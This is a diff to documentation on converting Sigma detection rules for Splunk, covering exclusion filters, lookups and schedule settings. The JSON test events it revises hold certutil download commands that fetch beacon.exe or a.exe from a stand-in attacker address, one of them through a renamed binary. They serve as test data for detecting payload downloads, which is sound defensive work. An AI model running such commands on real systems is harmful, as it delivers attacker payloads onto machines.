@@ -63,9 +63,9 @@ level: high
 ```
 ```json events
 [
-  {"_expect": true, "_note": "renamed copy", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.7/a.exe a.exe"},
-  {"_expect": false, "_note": "real certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/a.exe a.exe"},
-  {"_expect": false, "_note": "renamed, no download", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "cu.exe -hashfile a.exe SHA256"}
+  {"_expect": true, "_note": "An attacker downloads a payload with a renamed copy of certutil", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.7/a.exe a.exe"},
+  {"_expect": false, "_note": "The real certutil in System32 downloads a file under its own name", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/a.exe a.exe"},
+  {"_expect": false, "_note": "A renamed copy of certutil hashes a file without downloading anything", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "Description": "CertUtil.exe", "CommandLine": "cu.exe -hashfile a.exe SHA256"}
 ]
 ```
 
@@ -141,11 +141,11 @@ With RBA in place, throttle the risk incident rule rather than every risk rule. 
 
 ## Lookups or Sigma filters
 
-Every exclusion needs a home, and Splunk offers two. A lookup is a CSV or KV store table that a search consults at run time. A [Sigma filter](/docs/pipelines/filters) is a YAML file that the converter merges into the query. Both work, and teams argue about them because they suit different kinds of facts.
+Every exclusion needs a home, and Splunk offers two. A lookup is a CSV or KV store table that a search consults at run time. A [Sigma filter](/docs/pipelines#filters-for-exclusions) is a YAML file that the converter merges into the query. Both work, and teams argue about them because they suit different kinds of facts.
 
 Use lookups for facts about your environment that change often and that someone else owns. The list of vulnerability scanners, the jump hosts, and the VIP users all qualify. The asset team updates them without touching detection code, and every rule that consults the lookup gets the change at once. ESCU builds this in: every detection ends in a filter macro whose shipped definition is `search *`, and you put your lookup there.
 
-Use Sigma filters for exceptions that belong to one rule. "The software deployment agent runs certutil against our package server" is a fact about that rule's [false positives](/docs/testing). Keep it next to the rule in Git, review it in the same pull request, and convert it to every backend you run. A lookup edited in the Splunk UI has no review and no history. It is also the easiest place for an exclusion to widen silently.
+Use Sigma filters for exceptions that belong to one rule. "The software deployment agent runs certutil against our package server" is a fact about that rule's [false positives](/docs/first-rule#prove-it-with-events). Keep it next to the rule in Git, review it in the same pull request, and convert it to every backend you run. A lookup edited in the Splunk UI has no review and no history. It is also the easiest place for an exclusion to widen silently.
 
 The rule below catches certutil downloads. The team added a filter for the deployment agent, which fetches packages from `pkg.contoso.com`. Look at the filter tab and the events.
 
@@ -168,10 +168,10 @@ level: medium
 ```
 ```json events
 [
-  {"_expect": true, "_note": "plain download", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/beacon.exe C:\\Users\\Public\\b.exe"},
-  {"_expect": true, "_note": "name in path", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/pkg.contoso.com/beacon.exe C:\\Users\\Public\\b.exe"},
-  {"_expect": false, "_note": "deployment agent", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe", "CommandLine": "certutil.exe -urlcache -f https://pkg.contoso.com/agent/7.2.msi C:\\Windows\\ccmcache\\a.msi"},
-  {"_expect": false, "_note": "hash check", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\a.msi SHA256"}
+  {"_expect": true, "_note": "An attacker in a cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/beacon.exe C:\\Users\\Public\\b.exe"},
+  {"_expect": true, "_note": "An attacker hides the trusted package host in the download path", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/pkg.contoso.com/beacon.exe C:\\Users\\Public\\b.exe"},
+  {"_expect": false, "_note": "The SCCM agent downloads an installer from the internal package server", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe", "CommandLine": "certutil.exe -urlcache -f https://pkg.contoso.com/agent/7.2.msi C:\\Windows\\ccmcache\\a.msi"},
+  {"_expect": false, "_note": "A user in a cmd shell hashes an installer with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\a.msi SHA256"}
 ]
 ```
 ```yaml filter focus="9-10"
@@ -214,10 +214,10 @@ level: medium
 ```
 ```json events
 [
-  {"_expect": true, "_note": "plain download", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/beacon.exe C:\\Users\\Public\\b.exe"},
-  {"_expect": true, "_note": "name in path", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/pkg.contoso.com/beacon.exe C:\\Users\\Public\\b.exe"},
-  {"_expect": false, "_note": "deployment agent", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe", "CommandLine": "certutil.exe -urlcache -f https://pkg.contoso.com/agent/7.2.msi C:\\Windows\\ccmcache\\a.msi"},
-  {"_expect": false, "_note": "hash check", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\a.msi SHA256"}
+  {"_expect": true, "_note": "An attacker in a cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/beacon.exe C:\\Users\\Public\\b.exe"},
+  {"_expect": true, "_note": "An attacker hides the trusted package host in the download path", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -f http://203.0.113.7/pkg.contoso.com/beacon.exe C:\\Users\\Public\\b.exe"},
+  {"_expect": false, "_note": "The SCCM agent downloads an installer from the internal package server", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe", "CommandLine": "certutil.exe -urlcache -f https://pkg.contoso.com/agent/7.2.msi C:\\Windows\\ccmcache\\a.msi"},
+  {"_expect": false, "_note": "A user in a cmd shell hashes an installer with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\a.msi SHA256"}
 ]
 ```
 ```yaml filter focus="9-11"
@@ -250,7 +250,7 @@ description = Certutil fetching a file from a URL.
 search = Image="*\\certutil.exe" CommandLine="*urlcache*"
 ```
 
-The `[default]` window of 30 days suits a one-off backfill, not a schedule. Set it on the command line with `-O min_time=-20m -O max_time=-5m`, which also leaves a five-minute delay for late events (see [Late events](/docs/splunk/late-events)). The command line cannot set a cron schedule, a risk action or throttling. The Python backend accepts `query_settings` and `output_settings` for those. Most teams instead merge the generated stanzas with a small per-rule YAML file of Splunk settings in CI.
+The `[default]` window of 30 days suits a one-off backfill, not a schedule. Set it on the command line with `-O min_time=-20m -O max_time=-5m`, which also leaves a five-minute delay for late events (see [Late events](/docs/splunk#late-events)). The command line cannot set a cron schedule, a risk action or throttling. The Python backend accepts `query_settings` and `output_settings` for those. Most teams instead merge the generated stanzas with a small per-rule YAML file of Splunk settings in CI.
 
 > [!TIP] Put the index in the pipeline
 > The stanza's search has no `index=` term, so it runs against your role's default indexes. Add the index in a pipeline once rather than editing every stanza by hand.
@@ -278,4 +278,4 @@ When you convert a Sigma rule for Splunk, look up the ESCU equivalent for the sa
 - [ESCU: summariesonly_config macro](https://github.com/splunk/security_content/blob/develop/macros/summariesonly_config.yml)
 - [splunk/attack_data](https://github.com/splunk/attack_data)
 - [SigmaHQ threat hunting rules](https://github.com/SigmaHQ/sigma/tree/master/rules-threat-hunting)
-- [Sigma filters](/docs/pipelines/filters)
+- [Sigma filters](/docs/pipelines#filters-for-exclusions)
